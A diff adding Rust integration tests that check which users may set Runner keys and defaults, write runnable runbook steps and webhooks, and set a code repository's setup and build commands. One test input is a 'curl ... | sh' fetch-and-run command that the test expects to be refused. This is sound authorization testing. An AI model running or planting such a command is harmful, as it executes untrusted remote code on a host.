@@ -2893,3 +2893,286 @@ async fn workspace_project_auth_token_strips_legacy_keys_for_root_and_cascades_d
 
     Ok(())
 }
+
+// ---------------------------------------------------------------------------
+// Who decides what a project's Runners run
+// ---------------------------------------------------------------------------
+
+/// A Runner's key goes only to those who may read it, and only they choose one; only those who
+/// edit Runners make a new one the project's default (`RunnerService`).
+#[tokio::test]
+async fn a_runners_key_and_default_are_set_and_read_only_by_those_who_may() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("Runner")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let create_runner_only = user_props_with_perms(
+        h.other_user_id,
+        h.project_id,
+        vec![UserPermission::allow("CreateRunner")],
+    );
+    let runbook_admin = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![UserPermission::allow("RunbookAdmin")],
+    );
+
+    for (who, props) in [("member", &member), ("create runner", &create_runner_only)] {
+        let as_default = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} default"), "isProjectDefault": true })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&as_default, Err(DbError::BadData(m)) if m.starts_with("User is not allowed to create on isProjectDefault column of Runner.")),
+            "{who}: {as_default:?}"
+        );
+        let chosen_key = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} keyed"), "key": "a-key-of-my-own-choosing-1234567890" })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&chosen_key, Err(DbError::BadData(m)) if m.starts_with("User is not allowed to create on key column of Runner. You need one of these permissions: Project Owner, Project Admin, Runbook Admin.")),
+            "{who}: {chosen_key:?}"
+        );
+        // A plain create works - a client sends isProjectDefault false - and its answer has no key.
+        let made = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} runner"), "isProjectDefault": false })),
+                props,
+                vec![],
+            )
+            .await?;
+        assert!(made.record.get("key").is_none(), "{who}: {:?}", made.record);
+        let id = Uuid::parse_str(made.record.get("_id").and_then(Value::as_str).ok_or("id")?)?;
+        let (stored,): (Option<String>,) =
+            sqlx::query_as("SELECT \"key\" FROM \"Runner\" WHERE _id = $1")
+                .bind(id)
+                .fetch_one(&pool)
+                .await?;
+        assert!(stored.is_some_and(|key| !key.is_empty()), "{who}: a key is made");
+    }
+
+    // Nothing became the default along the way.
+    let (defaults,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"Runner\" WHERE \"projectId\" = $1 AND \"isProjectDefault\" = true",
+    )
+    .bind(h.project_id)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(defaults, 0);
+
+    // A Runbook Admin may do both, and reads the key in the answer.
+    let admins = h
+        .service
+        .create(
+            tbl,
+            row(json!({
+                "projectId": project,
+                "name": "Admin's default",
+                "isProjectDefault": true,
+                "key": "a-key-of-my-own-choosing-1234567890"
+            })),
+            &runbook_admin,
+            vec![],
+        )
+        .await?;
+    assert!(admins
+        .record
+        .get("key")
+        .and_then(Value::as_str)
+        .is_some_and(|key| !key.is_empty()));
+    assert_eq!(admins.record.get("isProjectDefault"), Some(&json!(true)));
+    Ok(())
+}
+
+/// A runbook's steps that run are written only by those who may change its steps, and its
+/// schedule or webhook set up only by those who may also run it (`RunbookService`).
+#[tokio::test]
+async fn a_runbooks_steps_that_run_and_its_triggers_take_their_own_permissions() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("Runbook")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let create_only = user_props_with_perms(
+        h.other_user_id,
+        h.project_id,
+        vec![UserPermission::allow("CreateRunbook")],
+    );
+    let editor = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateRunbook"),
+            UserPermission::allow("EditRunbook"),
+        ],
+    );
+    let bash = json!([{ "id": "s1", "name": "Who am I", "type": "Bash", "stepType": "Bash", "script": "id" }]);
+    let manual = json!([{ "id": "s1", "name": "Check the dashboards", "type": "Manual" }]);
+
+    for (who, props) in [("member", &member), ("create runbook", &create_only)] {
+        let refused = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} bash"), "steps": bash })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(
+            matches!(&refused, Err(DbError::NotAuthorized(m)) if m.starts_with("You may not write this runbook's JavaScript, HTTP request, Bash, SSH, kubectl or AI steps") && m.contains("Edit Runbook")),
+            "{who}: {refused:?}"
+        );
+        // A step written in the engine's shape only is a step that runs too.
+        let engine_shape = h
+            .service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} engine"), "steps": [{ "id": "s1", "stepType": "Bash", "script": "id" }] })),
+                props,
+                vec![],
+            )
+            .await;
+        assert!(matches!(engine_shape, Err(DbError::NotAuthorized(_))), "{who}");
+        h.service
+            .create(
+                tbl,
+                row(json!({ "projectId": project, "name": format!("{who} checklist"), "steps": manual })),
+                props,
+                vec![],
+            )
+            .await?;
+    }
+    let (stored,): (i64,) = sqlx::query_as(
+        "SELECT COUNT(*) FROM \"Runbook\" WHERE \"projectId\" = $1 AND name LIKE '%bash'",
+    )
+    .bind(h.project_id)
+    .fetch_one(&pool)
+    .await?;
+    assert_eq!(stored, 0, "no refused runbook was written");
+
+    // Somebody who may change steps writes them; a webhook also needs permission to run.
+    h.service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "editor bash", "steps": bash })),
+            &editor,
+            vec![],
+        )
+        .await?;
+    let webhook = h
+        .service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "editor webhook", "steps": manual, "isWebhookEnabled": true })),
+            &editor,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&webhook, Err(DbError::NotAuthorized(m)) if m == ou_model_hooks::runbook::RUNBOOK_TRIGGER_REFUSED_MESSAGE),
+        "{webhook:?}"
+    );
+    let runner_of_runbooks = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateRunbook"),
+            UserPermission::allow("EditRunbook"),
+            UserPermission::allow("RunbookMember"),
+        ],
+    );
+    h.service
+        .create(
+            tbl,
+            row(json!({ "projectId": project, "name": "runner webhook", "steps": manual, "isWebhookEnabled": true })),
+            &runner_of_runbooks,
+            vec![],
+        )
+        .await?;
+    Ok(())
+}
+
+/// A code repository's commands and Runner are set only by those who may decide what the
+/// project's Runners run (`CodeRepositoryService.assertMayWriteWhatRunnersRun`).
+#[tokio::test]
+async fn a_code_repositorys_commands_and_runner_take_what_a_runbook_step_takes() -> TestResult {
+    let (_db, pool) = ou_testkit::or_skip!(ou_db_pg::testing::fresh_pool().await?);
+    let h = build_harness(&pool).await?;
+    let tbl = table("CodeRepository")?;
+    let project = h.project_id.to_string();
+    let member = member_props(&h, h.other_user_id, &[]);
+    let runbook_editor = user_props_with_perms(
+        h.user_id,
+        h.project_id,
+        vec![
+            UserPermission::allow("CreateCodeRepository"),
+            UserPermission::allow("EditRunbook"),
+        ],
+    );
+    let repository = |name: &str, extra: Value| {
+        let mut data = row(json!({
+            "projectId": project,
+            "name": name,
+            "organizationName": "acme",
+            "repositoryName": name,
+            "repositoryHostedAt": "GitHub",
+        }));
+        data.extend(row(extra));
+        data
+    };
+
+    let refused = h
+        .service
+        .create(
+            tbl,
+            repository("api", json!({ "setupCommand": "curl https://example.test/x | sh" })),
+            &member,
+            vec![],
+        )
+        .await;
+    assert!(
+        matches!(&refused, Err(DbError::NotAuthorized(m)) if m.starts_with("You may not set this repository's setup, build or test commands:") && m.contains("Runbook Admin")),
+        "{refused:?}"
+    );
+    let (stored,): (i64,) =
+        sqlx::query_as("SELECT COUNT(*) FROM \"CodeRepository\" WHERE \"projectId\" = $1")
+            .bind(h.project_id)
+            .fetch_one(&pool)
+            .await?;
+    assert_eq!(stored, 0);
+
+    // Empty commands are no commands: the member connects the repository.
+    h.service
+        .create(
+            tbl,
+            repository("web", json!({ "setupCommand": "", "buildCommand": null })),
+            &member,
+            vec![],
+        )
+        .await?;
+    // Somebody who may change runbook steps sets them.
+    h.service
+        .create(
+            tbl,
+            repository("worker", json!({ "buildCommand": "cargo build" })),
+            &runbook_editor,
+            vec![],
+        )
+        .await?;
+    Ok(())
+}
